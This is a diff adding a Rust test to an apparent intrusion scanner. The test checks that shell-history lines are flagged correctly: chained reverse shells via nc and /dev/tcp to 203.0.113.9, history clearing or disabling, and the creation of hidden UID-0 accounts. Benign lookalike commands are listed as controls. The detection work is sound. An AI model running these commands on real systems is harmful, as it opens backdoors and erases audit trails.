@@ -323,3 +323,46 @@ fn replaced_libraries_of_packages_are_found() {
     assert!(!system.iter().any(|t| t.contains("libother") || t.contains("libfine")), "{system:?}");
     assert!(titles(&report, "FS-PACKAGE-CHANGED").iter().all(|t| !core.iter().any(|p| t.ends_with(p))));
 }
+
+#[test]
+fn history_judges_every_command_of_a_line() {
+    let sys = SysRoot::new("/nonexistent");
+    let cfg = Config::default();
+    let ctx = ScanCtx {
+        sys: &sys,
+        cfg: &cfg,
+        deep_pid_scan: false,
+        wallet_watch_secs: 0,
+        privileged: true,
+        processes: &[],
+        accounts: scanner::procinfo::read_accounts(&sys),
+    };
+    let judge = |c: &str| judge_command(&ctx, c).map(|(s, _)| s);
+    // a search skips only itself, not what follows it
+    assert_eq!(judge("apt install -y netcat && nc -e /bin/sh 203.0.113.9 443"), Some(Severity::High));
+    assert_eq!(judge("man nc; nc -e /bin/sh 203.0.113.9 443"), Some(Severity::High));
+    assert_eq!(judge("grep -r x /etc || bash -i >& /dev/tcp/203.0.113.9/4444 0>&1"), Some(Severity::High));
+    assert_eq!(judge("sudo apt update && sudo useradd -ou 0 -g 0 sysd"), Some(Severity::High));
+    // clearing or switching off the history
+    assert_eq!(judge("history -c"), Some(Severity::Medium));
+    assert_eq!(judge("history -cw"), Some(Severity::Medium));
+    assert_eq!(judge("history -wc"), Some(Severity::Medium));
+    assert_eq!(judge("export HISTFILESIZE=0"), Some(Severity::High));
+    assert_eq!(judge("set +o history"), Some(Severity::High));
+    // a second root
+    assert_eq!(judge("useradd -ou 0 -g 0 sysd"), Some(Severity::High));
+    assert_eq!(judge("usermod --uid 0 --non-unique anna"), Some(Severity::High));
+    for ordinary in [
+        "grep -r 'nc -e /bin/sh' /etc",
+        "man nc",
+        "apt search netcat; ls",
+        "history",
+        "history | tail",
+        "history -w",
+        "grep 'a;nc -e /bin/sh 1.2.3.4 1' notes",
+        "useradd -m -u 1001 anna",
+        "set -o history",
+    ] {
+        assert_eq!(judge(ordinary), None, "{ordinary}");
+    }
+}
